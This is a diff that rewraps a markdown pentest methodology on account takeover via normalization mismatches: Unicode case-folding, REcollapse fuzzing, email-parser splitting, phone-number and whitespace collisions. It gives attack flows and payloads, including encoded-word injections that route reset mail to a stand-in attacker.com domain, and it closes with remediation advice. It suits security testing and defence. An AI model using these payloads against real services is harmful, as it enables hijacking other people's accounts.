@@ -2,25 +2,39 @@
 
 ## Overview
 
-Input normalization mismatches between app components are reliable ATO source. Consistent pattern: one endpoint (registration, validation) normalizes input differently than another (password reset, login), creating gap allowing attacker to control which account is affected while controlling delivery address. Covers Unicode case-folding collisions, regex boundary fuzzing via REcollapse, email parser discrepancies, phone number normalization bypasses, and whitespace-based identity confusion.
+Input normalization mismatches between app components are reliable ATO source.
+Consistent pattern: one endpoint (registration, validation) normalizes input
+differently than another (password reset, login), creating gap allowing attacker
+to control which account is affected while controlling delivery address. Covers
+Unicode case-folding collisions, regex boundary fuzzing via REcollapse, email
+parser discrepancies, phone number normalization bypasses, and whitespace-based
+identity confusion.
 
 ---
 
 ## Indicators
 
-- Password reset flow lowercases email before lookup but sends token to supplied address
+- Password reset flow lowercases email before lookup but sends token to supplied
+  address
 - Unicode characters in email or username fields accepted at registration
-- Different app endpoints normalize same input differently (register vs. reset vs. login)
-- Phone number uniqueness validated as raw string before SMS delivery layer normalizes it
+- Different app endpoints normalize same input differently (register vs. reset
+  vs. login)
+- Phone number uniqueness validated as raw string before SMS delivery layer
+  normalizes it
 - Username lookup trims whitespace but registration does not
-- App uses mail library parsing RFC 2047 encoded-word headers (Ruby Mail gem, PHPMailer)
+- App uses mail library parsing RFC 2047 encoded-word headers (Ruby Mail gem,
+  PHPMailer)
 - Redirect/SSRF validation uses regex w/ `$` anchor in Python or `^`/`$` in Ruby
 
 ---
 
 ## Variant 1: Turkish Dotless-i and Kelvin Sign Case-Folding Collisions
 
-Some Unicode normalization routines perform case folding mapping non-ASCII characters to ASCII equivalents. If app lowercases user-supplied email for DB lookup but sends reset token to supplied (non-lowercased) address, attacker can register Unicode variant that folds to victim's email and receive victim's reset token.
+Some Unicode normalization routines perform case folding mapping non-ASCII
+characters to ASCII equivalents. If app lowercases user-supplied email for DB
+lookup but sends reset token to supplied (non-lowercased) address, attacker can
+register Unicode variant that folds to victim's email and receive victim's reset
+token.
 
 | Unicode Char | Code Point | Lowercases/Folds To |
 | --- | --- | --- |
@@ -35,10 +49,12 @@ Some Unicode normalization routines perform case folding mapping non-ASCII chara
 ### Attack Flow
 
 1. Identify victim email: `victim@target.example.com`
-2. Register attacker mailbox using Unicode variant: `vıctim@target.example.com` (dotless-i U+0131)
+2. Register attacker mailbox using Unicode variant: `vıctim@target.example.com`
+   (dotless-i U+0131)
 3. Trigger password reset for `vıctim@target.example.com`
 4. App lowercases input → `victim@target.example.com` → matches victim's account
-5. App sends reset token to **supplied** address `vıctim@target.example.com` (attacker's inbox)
+5. App sends reset token to **supplied** address `vıctim@target.example.com`
+   (attacker's inbox)
 6. Use token to reset victim's password
 
 ```http
@@ -70,17 +86,21 @@ for cp in range(0x10000):
 **Conditions required:**
 
 - Email provider must allow Unicode in local part (before `@`)
-- Unicode in domain part (e.g., `gmaıl.com`) typically blocked by outgoing mail servers — limit attacks to local part
+- Unicode in domain part (e.g., `gmaıl.com`) typically blocked by outgoing mail
+  servers — limit attacks to local part
 
 ---
 
 ## Variant 2: REcollapse — Regex and Normalization Fuzzing Methodology
 
-REcollapse systematically discovers input validation bypasses by fuzzing at positions where normalization or regex behavior is inconsistent. Three classes of pivot positions:
+REcollapse systematically discovers input validation bypasses by fuzzing at
+positions where normalization or regex behavior is inconsistent. Three classes
+of pivot positions:
 
 - **Start/end positions**: bytes before first or after last character
 - **Separator positions**: bytes adjacent to special characters (`.`, `@`, `/`)
-- **Normalization positions**: characters normalizing to different values in different libraries
+- **Normalization positions**: characters normalizing to different values in
+  different libraries
 
 ### Normalization Library Differences
 
@@ -91,7 +111,8 @@ unidecode.unidecode("hil°arde@target.example.com")  # → 'hildegarde@target.ex
 unidecode.unidecode("victim@exámple.com")            # → 'victim@example.com'
 ```
 
-If registration normalizes w/ one library and password reset uses another (or none), mismatch creates ATO path.
+If registration normalizes w/ one library and password reset uses another (or
+none), mismatch creates ATO path.
 
 ### Regex Boundary Inconsistencies
 
@@ -147,7 +168,8 @@ recollapse -e "victim@target.example.com" | ffuf -w - -u https://target.example.
 
 ## Variant 3: Email Parser Discrepancies (Splitting Email Atom)
 
-Email address validation and delivery use separate parsers. Gap enables domain spoofing, access control bypass, and sometimes RCE.
+Email address validation and delivery use separate parsers. Gap enables domain
+spoofing, access control bypass, and sometimes RCE.
 
 ### UUCP Bang-Path (Sendmail)
 
@@ -167,7 +189,8 @@ collab%attacker.com(@target.example.com
 
 Email headers support encoded-word format: `=?charset?encoding?data?=`
 
-Attack: inject `@`, `>`, and null bytes via encoded-word to split email at SMTP layer:
+Attack: inject `@`, `>`, and null bytes via encoded-word to split email at SMTP
+layer:
 
 ```
 # Probe for encoded-word parsing:
@@ -221,13 +244,16 @@ Attack chain (Punycode → CSS injection → CSRF → RCE):
 
 - Ruby Mail gem (508M+ downloads) parses encoded-word incl. UTF-7 charset
 - Null byte (`=00`) terminates SMTP `RCPT TO` after injected address
-- Domain-based access control via email (IdP, SSO, Zero Trust) is highest-impact target
+- Domain-based access control via email (IdP, SSO, Zero Trust) is highest-impact
+  target
 
 ---
 
 ## Variant 4: Phone Number Normalization Gap
 
-Validation compares phone numbers as raw strings for uniqueness; SMS delivery normalizes before sending. Different string representations of same physical number pass uniqueness validation but all deliver SMS to same device.
+Validation compares phone numbers as raw strings for uniqueness; SMS delivery
+normalizes before sending. Different string representations of same physical
+number pass uniqueness validation but all deliver SMS to same device.
 
 ```http
 # Account 1 — standard format:
@@ -255,7 +281,8 @@ recollapse -i "+15551234567" -e unicode
 
 ## Variant 5: Gmail Dot-Trick and Token Persistence After Email Change
 
-Gmail ignores dots: `victim@gmail.com` == `v.ictim@gmail.com`. App not normalizing email addresses treats these as distinct accounts.
+Gmail ignores dots: `victim@gmail.com` == `v.ictim@gmail.com`. App not
+normalizing email addresses treats these as distinct accounts.
 
 **Attack flow:**
 
@@ -279,7 +306,8 @@ Gmail ignores dots: `victim@gmail.com` == `v.ictim@gmail.com`. App not normalizi
 
 ## Variant 6: Unicode Whitespace Collision in Username Lookup
 
-Apps trimming whitespace during password reset but not during registration → collide w/ existing usernames.
+Apps trimming whitespace during password reset but not during registration →
+collide w/ existing usernames.
 
 ```
 1. Register username "admin " (trailing space) — accepted at registration
@@ -305,34 +333,46 @@ Apps trimming whitespace during password reset but not during registration → c
 
 ## Validation
 
-1. Register attacker account w/ Unicode/whitespace variant of known username or email
+1. Register attacker account w/ Unicode/whitespace variant of known username or
+   email
 2. Trigger password reset for variant
-3. Observe whether reset email is generated (normalization matched real account) + arrives at **attacker's** address
+3. Observe whether reset email is generated (normalization matched real account)
+   + arrives at **attacker's** address
 4. Attempt to use received token on victim's account
 
 **Confirming Phone Number Normalization Gap:**
 
 1. Register w/ standard format `+15551234567`
-2. Register again w/ `015551234567` — if accepted (not "already used"), gap exists
+2. Register again w/ `015551234567` — if accepted (not "already used"), gap
+   exists
 3. Both SMS arrive at same phone → gap confirmed
 
 **Confirming Email Parser Discrepancies:**
 
 1. Send encoded-word probe: `=?utf-8?q?=41=42=43collab?=@target.example.com`
 2. Watch oast.pro for SMTP interaction showing decoded address
-3. If decoded: escalate to full `@` injection via `=?x?q?=40attacker.com=3e=00?=`
+3. If decoded: escalate to full `@` injection via
+   `=?x?q?=40attacker.com=3e=00?=`
 
 ---
 
 ## Key Takeaways
 
-- **Normalize at storage, not at lookup**: apply same transformation as all downstream components before storing or comparing identifiers
-- **Send tokens to canonical stored address**, never to address supplied in reset request
-- **Reject at registration time** any identifier that normalizes to already-registered value
-- **Use `\Z` instead of `$`** in Python regex anchors to prevent newline injection bypass
+- **Normalize at storage, not at lookup**: apply same transformation as all
+  downstream components before storing or comparing identifiers
+- **Send tokens to canonical stored address**, never to address supplied in
+  reset request
+- **Reject at registration time** any identifier that normalizes to
+  already-registered value
+- **Use `\Z` instead of `$`** in Python regex anchors to prevent newline
+  injection bypass
 - **Use `\A`/`\z` instead of `^`/`$`** in Ruby to anchor at string boundaries
-- **Validate + normalize phone numbers** w/ single consistent library (e.g., libphonenumber) before uniqueness check
+- **Validate + normalize phone numbers** w/ single consistent library (e.g.,
+  libphonenumber) before uniqueness check
 - **Invalidate all active reset tokens** when user changes email or phone number
-- **Email parser trust boundary**: validation + delivery use different parsers — never trust that email string validator saw is same string mail server will route
+- **Email parser trust boundary**: validation + delivery use different parsers —
+  never trust that email string validator saw is same string mail server will
+  route
 - REcollapse tool automates payload generation: `pip install recollapse`
-- Normalization gap pattern applies beyond authentication: coupon code validation, invite code deduplication, username deduplication
+- Normalization gap pattern applies beyond authentication: coupon code
+  validation, invite code deduplication, username deduplication
